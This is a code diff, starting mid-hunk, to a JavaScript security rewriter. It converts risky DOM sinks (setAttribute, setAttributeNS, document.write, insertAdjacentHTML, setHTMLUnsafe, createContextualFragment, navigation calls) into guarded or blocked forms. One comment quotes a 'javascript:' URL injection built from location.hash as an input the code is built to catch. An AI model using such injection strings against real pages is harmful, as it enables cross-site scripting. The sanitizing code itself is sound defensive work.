+              start: flow.sink.location.pos,
+              end: flow.sink.location.endPos,
+              replacement: '/* [blocked: unsafe ' + method + ' event handler] */ void 0',
+            });
+            continue;
+          }
+          const prefixArgs = args.slice(0, valIdx).join(', ');
+          const valExpr = args[valIdx];
+          const restArgs = args.length > valIdx + 1 ? ', ' + args.slice(valIdx + 1).join(', ') : '';
           handledSinkSpans.add(spanKey);
           replacements.push({
             start: flow.sink.location.pos,
             end: flow.sink.location.endPos,
-            replacement: '/* [blocked: unsafe setAttribute event handler] */ void 0',
+            replacement: '(function(){var __u=__safeNav(' + valExpr +
+              ');if(__u!==undefined)' + recv + '.' + method + '(' + prefixArgs +
+              ',__u' + restArgs + ')}())',
           });
           continue;
         }
-        const attrExpr = args[0];
-        const valExpr = args[1];
-        const restArgs = args.length > 2 ? ', ' + args.slice(2).join(', ') : '';
-        handledSinkSpans.add(spanKey);
-        replacements.push({
-          start: flow.sink.location.pos,
-          end: flow.sink.location.endPos,
-          replacement: '(function(){var __u=__safeNav(' + valExpr +
-            ');if(__u!==undefined)' + recv + '.setAttribute(' + attrExpr +
-            ',__u' + restArgs + ')}())',
-        });
-        continue;
       }
     }
 
     // Case 2b: call-based navigation (`location.assign(x)`, `location.replace(x)`,
     // `navigation.navigate(x)`, `window.open(x, ...)`, `open(x, ...)`).
-    const navCallMatch = stmtText.match(/^([\s\S]+?)\(([\s\S]*)\)\s*;?$/);
-    const assignMatch = stmtText.match(/^([^=()]+?)\s*=\s*([\s\S]+?);?$/);
-    if (isNav && !assignMatch && navCallMatch) {
-      const calleeText = navCallMatch[1].trim();
-      const args = splitTopLevelCallArgs(navCallMatch[2]);
+    if (isNav && parsedCall) {
+      const args = parsedCall.args;
       if (args.length >= 1) {
         const urlArg = args[0];
         const tailArgs = args.length > 1 ? ', ' + args.slice(1).join(', ') : '';
@@ -30393,16 +30774,17 @@ function convertJsFile(jsSource, trace, filename) {
           start: flow.sink.location.pos,
           end: flow.sink.location.endPos,
           replacement: '(function(){var __u=__safeNav(' + urlArg +
-            ');if(__u!==undefined)' + calleeText + '(__u' + tailArgs + ')}())',
+            ');if(__u!==undefined)' + parsedCall.calleeText + '(__u' + tailArgs + ')}())',
         });
         continue;
       }
     }
 
-    // Case 2c: assignment (`location.href = rhs`, `el.src = rhs`, `window.location = rhs`, etc.).
-    if (isNav && assignMatch) {
-      const target = assignMatch[1].trim();
-      const rhs = assignMatch[2].trim();
+    // Case 2c: assignment (`location.href = rhs`, `document.querySelector("a").href = rhs`,
+    // `el.src = rhs`, `window.location = rhs`, etc.).
+    if (isNav && parsedAssign) {
+      const target = parsedAssign.target;
+      const rhs = parsedAssign.rhs;
       // Only skip if RHS is a pure single safe string literal (NEVER fooled
       // by `"javascript:" + location.hash + ""`).
       if (isPureStringLiteralExpr(rhs) && !isDangerousStaticUrl(rhs.slice(1, -1))) {
@@ -30453,6 +30835,7 @@ function convertJsFile(jsSource, trace, filename) {
     const isDocWriteln =
       text === 'Document.writeln' || text === 'document.writeln';
     const isSetAttr = c.callee.methodName === 'setAttribute';
+    const isSetAttrNS = c.callee.methodName === 'setAttributeNS';
 
     if (isEval) {
       const arg0 = c.args[0];
@@ -30534,25 +30917,25 @@ function convertJsFile(jsSource, trace, filename) {
       }
       // Bare dynamic/tainted document.write(expr) → safe createTextNode.
       const callSlice = sliceStatement(jsSource, c.site);
-      const callMatch = callSlice && callSlice.match(/^[\s\S]+?\(([\s\S]*)\)\s*;?$/);
-      if (callMatch) {
-        const rawArgs = splitTopLevelCallArgs(callMatch[1]);
-        if (rawArgs.length >= 1) {
-          const textExpr = rawArgs.length === 1
-            ? 'String(' + rawArgs[0] + ')' + (isDocWriteln ? ' + "\\n"' : '')
-            : '[' + rawArgs.join(', ') + '].join("")' + (isDocWriteln ? ' + "\\n"' : '');
-          replacements.push({
-            start: c.site.pos,
-            end: c.site.endPos,
-            replacement: 'document.body.appendChild(document.createTextNode(' + textExpr + '))',
-          });
-        }
+      const parsedDocWrite = callSlice && splitTopLevelCall(callSlice);
+      if (parsedDocWrite && parsedDocWrite.args.length >= 1) {
+        const rawArgs = parsedDocWrite.args;
+        const textExpr = rawArgs.length === 1
+          ? 'String(' + rawArgs[0] + ')' + (isDocWriteln ? ' + "\\n"' : '')
+          : '[' + rawArgs.join(', ') + '].join("")' + (isDocWriteln ? ' + "\\n"' : '');
+        replacements.push({
+          start: c.site.pos,
+          end: c.site.endPos,
+          replacement: 'document.body.appendChild(document.createTextNode(' + textExpr + '))',
+        });
       }
       continue;
     }
-    if (isSetAttr) {
-      const attrArg = c.args[0];
-      const valArg = c.args[1];
+    if (isSetAttr || isSetAttrNS) {
+      const attrArg = isSetAttrNS ? c.args[1] : c.args[0];
+      const valArg = isSetAttrNS ? c.args[2] : c.args[1];
+      const valIdx = isSetAttrNS ? 2 : 1;
+      const method = isSetAttrNS ? 'setAttributeNS' : 'setAttribute';
       const spanKey = c.site.pos + ':' + c.site.endPos;
       if (handledSinkSpans.has(spanKey)) continue;
       if (attrArg && attrArg.kind === 'concrete' && typeof attrArg.value === 'string') {
@@ -30562,7 +30945,7 @@ function convertJsFile(jsSource, trace, filename) {
           replacements.push({
             start: c.site.pos,
             end: c.site.endPos,
-            replacement: '/* [blocked: unsafe setAttribute event handler] */ void 0',
+            replacement: '/* [blocked: unsafe ' + method + ' event handler] */ void 0',
           });
           continue;
         }
@@ -30574,7 +30957,7 @@ function convertJsFile(jsSource, trace, filename) {
               replacements.push({
                 start: c.site.pos,
                 end: c.site.endPos,
-                replacement: '/* [blocked: unsafe URL setAttribute] */ void 0',
+                replacement: '/* [blocked: unsafe URL ' + method + '] */ void 0',
               });
             }
             continue;
@@ -30585,18 +30968,21 @@ function convertJsFile(jsSource, trace, filename) {
              (Array.isArray(valArg.labels) && valArg.labels.length > 0)));
           if (hasTaint) {
             const stmtText = sliceStatement(jsSource, c.site);
-            const setAttrMatch = stmtText && stmtText.match(/^([\s\S]+?)\.setAttribute\s*\(([\s\S]*)\)\s*;?$/);
-            if (setAttrMatch) {
-              const recv = setAttrMatch[1].trim();
-              const args = splitTopLevelCallArgs(setAttrMatch[2]);
-              if (args.length >= 2) {
-                const restArgs = args.length > 2 ? ', ' + args.slice(2).join(', ') : '';
+            const parsedSet = stmtText && splitTopLevelCall(stmtText);
+            if (parsedSet && parsedSet.args.length > valIdx) {
+              const mSet = parsedSet.calleeText.match(/^([\s\S]+?)\.(setAttribute|setAttributeNS)$/);
+              if (mSet) {
+                const recv = mSet[1].trim();
+                const prefixArgs = parsedSet.args.slice(0, valIdx).join(', ');
+                const restArgs = parsedSet.args.length > valIdx + 1
+                  ? ', ' + parsedSet.args.slice(valIdx + 1).join(', ')
+                  : '';
                 handledSinkSpans.add(spanKey);
                 replacements.push({
                   start: c.site.pos,
                   end: c.site.endPos,
-                  replacement: '(function(){var __u=__safeNav(' + args[1] +
-                    ');if(__u!==undefined)' + recv + '.setAttribute(' + args[0] +
+                  replacement: '(function(){var __u=__safeNav(' + parsedSet.args[valIdx] +
+                    ');if(__u!==undefined)' + recv + '.' + method + '(' + prefixArgs +
                     ',__u' + restArgs + ')}())',
                 });
                 continue;
@@ -30608,21 +30994,89 @@ function convertJsFile(jsSource, trace, filename) {
     }
   }
 
-  // --- 5. insertAdjacentHTML → createElement + insertBefore/appendChild -
+  // --- 5. insertAdjacentHTML / setHTMLUnsafe / createContextualFragment -
   for (const c of trace.calls || []) {
     if (!matchesFile(c.site)) continue;
-    if (!c.callee || c.callee.methodName !== 'insertAdjacentHTML') continue;
+    const methodName = c.callee && c.callee.methodName;
+    if (methodName !== 'insertAdjacentHTML' &&
+        methodName !== 'setHTMLUnsafe' &&
+        methodName !== 'createContextualFragment') {
+      continue;
+    }
+
+    const stmtText = jsSource.slice(c.site.pos, c.site.endPos);
+    const parsedCall = splitTopLevelCall(stmtText);
+    if (!parsedCall) continue;
+    const mRecv = parsedCall.calleeText.match(/^([\s\S]+?)\.(insertAdjacentHTML|setHTMLUnsafe|createContextualFragment)$/);
+    if (!mRecv) continue;
+    const recv = mRecv[1].trim();
+
+    if (methodName === 'setHTMLUnsafe') {
+      const htmlArg = c.args[0];
+      let body = null;
+      if (htmlArg && htmlArg.kind === 'concrete' && typeof htmlArg.value === 'string') {
+        const parsed = html.parse(htmlArg.value);
+        body = emitDomCalls(parsed, recv);
+      } else if (typeof HtmlTemplates.extractCallArgTemplate === 'function') {
+        const tpl = HtmlTemplates.extractCallArgTemplate(
+          jsSource, c.site.pos, 0, filename || '<input>.js', astCache
+        );
+        if (tpl && tpl.kind === 'concrete' && tpl.nodes) {
+          body = emitDomCalls(tpl.nodes, recv);
+        } else if (tpl && tpl.kind === 'child' && tpl.child) {
+          body = emitChildBlock(tpl.child, recv, jsSource).join('\n');
+        }
+      }
+      if (body === null) continue;
+      const rawRewrite = {
+        start: c.site.pos,
+        end: c.site.endPos,
+        replacement: body ? (recv + '.replaceChildren();\n' + body) : (recv + '.replaceChildren();'),
+        isMultiStmt: !!body,
+        singleSite: true,
+      };
+      const siteCtx = siteContextByPos[c.site.pos + ':' + c.site.endPos] || null;
+      replacements.push(wrapReplacementForContext(rawRewrite, siteCtx));
+      continue;
+    }
+
+    if (methodName === 'createContextualFragment') {
+      const htmlArg = c.args[0];
+      let body = null;
+      if (htmlArg && htmlArg.kind === 'concrete' && typeof htmlArg.value === 'string') {
+        const parsed = html.parse(htmlArg.value);
+        body = emitDomCalls(parsed, '__f');
+      } else if (typeof HtmlTemplates.extractCallArgTemplate === 'function') {
+        const tpl = HtmlTemplates.extractCallArgTemplate(
+          jsSource, c.site.pos, 0, filename || '<input>.js', astCache
+        );
+        if (tpl && tpl.kind === 'concrete' && tpl.nodes) {
+          body = emitDomCalls(tpl.nodes, '__f');
+        } else if (tpl && tpl.kind === 'child' && tpl.child) {
+          body = emitChildBlock(tpl.child, '__f', jsSource).join('\n');
+        }
+      }
+      if (body === null) continue;
+      const lines = ['(function(){', '  var __f = document.createDocumentFragment();'];
+      if (body) {
+        for (const l of body.split('\n')) lines.push('  ' + l);
+      }
+      lines.push('  return __f;', '})()');
+      replacements.push({
+        start: c.site.pos,
+        end: c.site.endPos,
+        replacement: lines.join('\n'),
+      });
+      continue;
+    }
+
+    // insertAdjacentHTML(position, html)
     const pos = c.args[0];
     const htmlArg = c.args[1];
     if (!pos || pos.kind !== 'concrete' || typeof pos.value !== 'string') continue;
     const position = pos.value;
     const known = ['beforebegin', 'afterbegin', 'beforeend', 'afterend'];
     if (known.indexOf(position) < 0) continue;
-
-    const stmtText = jsSource.slice(c.site.pos, c.site.endPos);
-    const m = stmtText.match(/^(.+?)\.insertAdjacentHTML\s*\(/);
-    if (!m) continue;
-    const recv = m[1];
 
     let body = null;
     if (htmlArg && htmlArg.kind === 'concrete' && typeof htmlArg.value === 'string') {
